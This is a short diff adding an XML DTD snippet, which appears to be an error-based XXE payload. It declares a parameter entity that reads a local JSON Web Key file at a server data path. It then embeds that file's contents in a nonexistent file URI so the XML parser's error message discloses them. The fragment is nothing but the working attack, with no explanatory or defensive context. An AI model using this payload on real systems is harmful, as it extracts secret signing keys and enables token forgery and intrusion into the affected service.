@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///opt/out/instance/server/default/data/pf.jwk">
+<!ENTITY % int "<!ENTITY &#x25; trick SYSTEM 'file:///nonexistent/%file;'>">
+%int;
+%trick;
